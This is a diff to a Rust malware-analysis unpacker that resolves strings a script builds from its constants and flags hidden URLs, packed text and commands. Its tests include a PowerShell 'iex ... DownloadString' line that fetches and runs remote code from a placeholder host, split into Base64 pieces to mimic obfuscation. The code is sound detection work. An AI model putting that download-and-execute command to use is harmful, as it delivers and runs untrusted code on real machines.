@@ -8,7 +8,7 @@
 //! packed is reported.
 
 use crate::document::{kind_of, DocumentFeatures};
-use crate::{filters, mime, script, shellcode};
+use crate::{filters, fold, mime, script, shellcode};
 use regex::Regex;
 use serde::{Deserialize, Serialize};
 use std::collections::BTreeSet;
@@ -121,7 +121,12 @@ fn from_hex(digits: &str) -> Vec<u8> {
 fn packing_steps(chain: &str) -> usize {
     chain
         .split(" > ")
-        .filter(|step| !matches!(*step, "UTF-16" | "joined text" | "reversed text"))
+        .filter(|step| {
+            !matches!(
+                *step,
+                "UTF-16" | "joined text" | "resolved text" | "reversed text"
+            )
+        })
         .count()
 }
 
@@ -206,6 +211,9 @@ fn bytes_found(
         return;
     }
     work.bytes += bytes.len();
+    // A program under a key is told by a long text. This is looked at first: under some keys
+    // the bytes read as text, and under others their start unpacks as if it were compressed
+    let program = shellcode::hidden_program(bytes);
     // Text of two bytes a character, also when a few bytes of something else are before it
     let wide = (0..=MOST_BEFORE.min(bytes.len() - 8))
         .find_map(|skipped| as_wide_text(&bytes[skipped..]).filter(|text| is_clean(text)));
@@ -244,7 +252,7 @@ fn bytes_found(
             );
         }
     }
-    if let Some(text) = as_text(bytes) {
+    if let Some(text) = as_text(bytes).filter(|_| program.is_none()) {
         return text_found(features, original, text, chain, depth, work);
     }
     let place = format!("unpacked data ({chain})");
@@ -267,7 +275,7 @@ fn bytes_found(
         return;
     }
     // Data that is compressed without a header, as the scripts of PowerShell pack it
-    if bytes.len() >= 16 {
+    if bytes.len() >= 16 && program.is_none() {
         if let Some(unpacked) = filters::inflate(bytes, LARGEST_TOTAL, false) {
             let is_something = as_text(&unpacked).is_some()
                 || as_wide_text(&unpacked).is_some()
@@ -286,11 +294,8 @@ fn bytes_found(
     }
     // Shellcode, as it is or under a key, and a program under a key
     let hits = shellcode::scan(bytes);
-    let key = hits
-        .iter()
-        .map(|hit| hit.key)
-        .find(|key| *key != 0)
-        .or_else(|| shellcode::hidden_program(bytes))
+    let key = program
+        .or_else(|| hits.iter().map(|hit| hit.key).find(|key| *key != 0))
         .or_else(|| {
             UNDER_KEY
                 .iter()
@@ -459,6 +464,113 @@ fn shows_more(original: &str, run: &Joined, whole: &str) -> bool {
                 .iter()
                 .any(|piece| piece.to_ascii_lowercase().contains(&word))
         })
+}
+
+/// Whether a run of letters and digits is packed data and not a path or a long name: hex
+/// digits, or as mixed as Base64 is.
+fn is_packed(run: &str) -> bool {
+    let has = |wanted: fn(&u8) -> bool| run.as_bytes().iter().any(wanted);
+    let is_hex = run.bytes().all(|byte| byte.is_ascii_hexdigit());
+    let slashes = run.bytes().filter(|byte| *byte == b'/').count();
+    let different: BTreeSet<u8> = run.bytes().collect();
+    is_hex && different.len() >= 6
+        || has(u8::is_ascii_uppercase)
+            && has(u8::is_ascii_lowercase)
+            // Names in a path have a digit here and there, Base64 has them all over
+            && run.bytes().filter(u8::is_ascii_digit).count() * 25 >= run.len()
+            && different.len() >= 16
+            && slashes * 16 <= run.len()
+}
+
+/// Works out the texts that a script builds from its constants, and looks at those that show
+/// what the file does not show: an address on a host that is not named in it, a command, or
+/// text that is packed.
+fn constants(
+    features: &mut DocumentFeatures,
+    original: &str,
+    text: &str,
+    chain: &str,
+    depth: usize,
+    work: &mut Work,
+) {
+    static PACKED: OnceLock<Regex> = OnceLock::new();
+    static HOST: OnceLock<Regex> = OnceLock::new();
+    let packed = pattern(&PACKED, r"[A-Za-z0-9+/]{40,}");
+    let host = pattern(&HOST, r#"(?i)https?://[^\s"'<>\)\]/?#]+"#);
+    let results = fold::constants(text);
+    if results.is_empty() {
+        return;
+    }
+    let mut seen = original.to_ascii_lowercase();
+    seen.push('\n');
+    seen.push_str(&text.to_ascii_lowercase());
+    seen.push('\n');
+    seen.push_str(&features.text.to_ascii_lowercase());
+    let is_new = |word: &str| !seen.contains(&word.to_ascii_lowercase());
+
+    let mut telling: Vec<String> = Vec::new();
+    let mut plain: Vec<String> = Vec::new();
+    for result in results {
+        if host.find_iter(&result).any(|found| is_new(found.as_str()))
+            || packed
+                .find_iter(&addresses().replace_all(&result, " "))
+                .any(|found| is_packed(found.as_str()) && is_new(found.as_str()))
+        {
+            telling.push(result);
+            continue;
+        }
+        let mut scratch = DocumentFeatures::default();
+        script::checks(&mut scratch, "", &result);
+        let shows_command = scratch
+            .indicators
+            .iter()
+            .flat_map(|indicator| indicator.evidence.iter())
+            .any(|evidence| is_new(evidence.trim_start_matches(": ")));
+        if shows_command {
+            telling.push(result);
+        } else if addresses()
+            .find_iter(&result)
+            .any(|found| is_new(found.as_str()))
+        {
+            plain.push(result);
+        }
+    }
+    // Text that is added to piece by piece gives every stage of it: only the last is kept
+    let last = |results: Vec<String>| -> Vec<String> {
+        let mut results = results;
+        results.sort_by_key(|result| std::cmp::Reverse(result.len()));
+        let mut kept: Vec<String> = Vec::new();
+        for result in results {
+            if kept.len() >= MOST_RESULTS {
+                break;
+            }
+            if !kept.iter().any(|longer| longer.contains(result.trim())) {
+                kept.push(result);
+            }
+        }
+        kept
+    };
+    for result in last(telling) {
+        if work.tried >= MOST_TRIED {
+            break;
+        }
+        work.tried += 1;
+        text_found(
+            features,
+            original,
+            result,
+            &step(chain, "resolved text"),
+            depth + 1,
+            work,
+        );
+    }
+    // An address on a host that the file names anyway hides nothing. It is only listed
+    for result in last(plain) {
+        for address in addresses().find_iter(&result) {
+            features.text.push_str(address.as_str());
+            features.text.push('\n');
+        }
+    }
 }
 
 /// Unpacks what is packed in a text. `top` is true for the text of the document itself.
@@ -694,6 +806,10 @@ fn unpack_text(
             work,
         );
     }
+
+    // What a script builds in other ways than those above. This is last, so that only what
+    // they did not show is reported
+    constants(features, original, text, chain, depth, work);
 }
 
 /// Unpacks what is packed in the text of a document, and adds what comes out to the text
@@ -936,5 +1052,40 @@ mod tests {
         let features = unpacked("u = StrReverse(\"txt.a/tset.elpmaxe//:ptth\")");
         assert_eq!(chains(&features), ["reversed text"]);
         assert_eq!(features.decoded[0].text, "http://example.test/a.txt");
+    }
+
+    #[test]
+    fn what_a_script_builds_from_its_constants_is_searched() {
+        let features =
+            unpacked("a = \"htt\"\nb = \"p://one.exam\"\nc = a & b & \"ple.test/a.bin\"");
+        assert_eq!(chains(&features), ["resolved text"]);
+        assert_eq!(ids(&features), ["packed_text", "hidden_url"]);
+        assert!(features.text.contains("http://one.example.test/a.bin"));
+
+        // What comes out is unpacked further
+        let command = "iex (New-Object Net.WebClient).DownloadString('http://one.example.test/a')";
+        let packed = base64(command.as_bytes());
+        // In pieces that are too short to be unpacked alone
+        let mut script = "$a = ''\n".to_string();
+        for piece in packed.as_bytes().chunks(16) {
+            script += &format!("$a = $a + '{}'\n", String::from_utf8_lossy(piece));
+        }
+        let features = unpacked(&script);
+        assert!(chains(&features)
+            .iter()
+            .any(|chain| chain.ends_with("> Base64")));
+        assert!(ids(&features).contains(&"script_downloads"));
+    }
+
+    #[test]
+    fn ordinary_scripts_that_join_paths_hide_nothing() {
+        // The host is named in the file: the address is listed and is no indicator
+        let features = unpacked(
+            "$base = \"https://one.example.test/download/B/1/7/B1783FE9/ENU/x64\"\nGet -Url \"${base}/SharedManagementObjects.msi\"\n$p = \"$PSScriptRoot\" + '/PSCompatibilityCollector/PSCompatibilityCollector2.psm1'",
+        );
+        assert_eq!(ids(&features), Vec::<&str>::new());
+        assert!(features.text.contains(
+            "https://one.example.test/download/B/1/7/B1783FE9/ENU/x64/SharedManagementObjects.msi"
+        ));
     }
 }
